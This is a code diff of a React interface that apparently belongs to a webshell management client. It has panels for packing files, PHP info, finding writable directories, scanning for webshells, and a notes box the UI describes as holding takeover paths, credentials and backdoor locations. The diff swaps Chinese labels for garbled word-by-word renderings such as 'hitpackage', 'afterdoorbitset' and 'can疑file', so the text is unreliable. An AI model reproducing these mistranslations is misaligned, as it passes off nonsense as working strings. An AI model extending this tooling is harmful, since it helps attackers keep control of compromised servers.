+          <ArchiveIcon className={`size-3.5 ${busy && lastOp === "zip" ? "animate-pulse" : ""}`} /> hitpackage
         </DBtn>
         <DBtn onClick={() => run("unzip")} disabled={busy}>
-          <FolderUpIcon className={`size-3.5 ${busy && lastOp === "unzip" ? "animate-pulse" : ""}`} /> 解包
+          <FolderUpIcon className={`size-3.5 ${busy && lastOp === "unzip" ? "animate-pulse" : ""}`} /> solvepackage
         </DBtn>
         <DBtn onClick={() => { setDst(src ? deriveDst("zip", src) : ""); }} disabled={busy || !src}>
-          推导目标
+          pushguidetarget
         </DBtn>
       </div>
-      <DPre>{out || "（结果：打包回 OK <字节数>，解包回 OK <条目数>，跳过的异常条目会附在尾部）"}</DPre>
+      <DPre>{out || "（result：hitpackageback OK <bytecount>，solvepackageback OK <entrycount>，skippassedofexceptionentrysessionattachintaildepartment）"}</DPre>
     </div>
   );
 }
 
-// ---------- PHP 工具 ----------
+// ---------- PHP tool ----------
 
 function PHPToolPanel({ target }: { target: WSTarget }) {
   const [out, setOut] = React.useState("");
   const { busy, ext } = useRunner(target);
   const run = async (op: string) => {
     const r = await ext(op, {});
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
   const scan = async () => {
-    const root = window.prompt("扫描根目录（留空=DOCUMENT_ROOT）", "");
+    const root = window.prompt("scanrootdirectory（keepempty=DOCUMENT_ROOT）", "");
     const r = await ext("php_scan", { src_path: root || "" });
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
   return (
     <div className="space-y-2 text-sm">
       <div className="flex flex-wrap gap-1">
-        <DBtn onClick={() => run("php_info")} disabled={busy}>PHP 信息</DBtn>
-        <DBtn onClick={() => run("php_writedirs")} disabled={busy}>可写目录</DBtn>
-        <DBtn onClick={scan} disabled={busy}>WebShell 扫描</DBtn>
+        <DBtn onClick={() => run("php_info")} disabled={busy}>PHP information</DBtn>
+        <DBtn onClick={() => run("php_writedirs")} disabled={busy}>canwritedirectory</DBtn>
+        <DBtn onClick={scan} disabled={busy}>WebShell scan</DBtn>
       </div>
-      <DPre>{out || "（结果 JSON：phpinfo 摘要 / 可写目录 / 可疑文件）"}</DPre>
+      <DPre>{out || "（result JSON：phpinfo summary / canwritedirectory / can疑file）"}</DPre>
     </div>
   );
 }
 
-// ---------- 笔记 ----------
+// ---------- 笔record ----------
 
 function NotePanel({ target }: { target: WSTarget }) {
   const [note, setNote] = React.useState(target.note || "");
@@ -1128,9 +1128,9 @@ function NotePanel({ target }: { target: WSTarget }) {
   };
   return (
     <div className="space-y-2 text-sm">
-      <div className="text-xs text-zinc-500">会话笔记（跟随目标保存：接管路径/凭据/后门位置）。</div>
+      <div className="text-xs text-zinc-500">session笔record（followrandomtargetsave：connect管path/credential/afterdoorbitset）。</div>
       <textarea className="h-48 w-full rounded border border-zinc-700 bg-zinc-800 p-2 text-xs text-zinc-200" value={note} onChange={(e) => setNote(e.target.value)} />
-      <DBtn onClick={save}>{saved ? "已保存 ✓" : "保存笔记"}</DBtn>
+      <DBtn onClick={save}>{saved ? "alreadysave ✓" : "save笔record"}</DBtn>
     </div>
   );
 }
